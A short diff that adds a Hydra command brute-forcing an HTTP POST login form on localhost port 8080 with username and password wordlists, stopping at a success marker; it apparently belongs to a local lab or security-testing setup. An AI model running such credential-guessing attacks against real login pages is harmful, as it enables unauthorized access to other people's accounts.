@@ -1,0 +1,2 @@
+hydra -L wordlists/usernames.txt -P wordlists/passwords.txt localhost http
+-post-form "/login:username=^USER^&password=^PASS^:S=LOGIN_SUCESSO" -s 8080 -t 4 -V -F -I
